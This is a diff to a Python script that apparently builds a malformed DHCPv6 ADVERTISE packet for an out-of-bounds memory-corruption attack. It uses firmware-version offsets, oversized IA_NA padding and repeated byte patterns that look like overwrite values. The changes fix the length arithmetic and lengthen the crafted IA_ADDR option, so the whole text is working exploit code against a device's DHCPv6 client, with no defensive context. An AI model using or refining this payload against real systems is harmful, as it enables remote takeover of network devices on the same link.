@@ -486,12 +486,15 @@ def load_offsets(fw_version):
 def craft_oob_advertise(txid, cid, iaid):
     cid_opt = dhcp6_option(OPT_CLIENTID, cid)
     sid_opt = dhcp6_option(OPT_SERVERID, server_duid())
-    non_pad = 4 + len(cid_opt) + len(sid_opt) + 4 + 4 + 8 + 4 + 4 + 8
+    ia_addr_full = 24
+    non_pad = 4 + len(cid_opt) + len(sid_opt) + 4 + 4 + 8 + 4 + 4 + ia_addr_full
     pad_data = max(2044 - non_pad, 0)
     ia_data = iaid + struct.pack('>II', 3600, 5400)
     ia_data += struct.pack('>HH', 0xFFFF, pad_data) + bytes(range(256)) * (pad_data // 256) + bytes(range(pad_data % 256))
-    ia_data += struct.pack('>HH', OPT_IA_ADDR, 24)
+    ia_data += struct.pack('>HH', OPT_IA_ADDR, ia_addr_full)
     ia_data += b'\x20\x01\x0d\xb8\x9f\x9f\x41\xff'
+    ia_data += b'\x9f\x41\xff\x9f\x41\xff\x9f\x41'
+    ia_data += struct.pack('>II', 300, 600)
     return dhcp6_msg(DHCP6_ADVERTISE, txid,
                      cid_opt + sid_opt + dhcp6_option(OPT_IA_NA, ia_data))
 
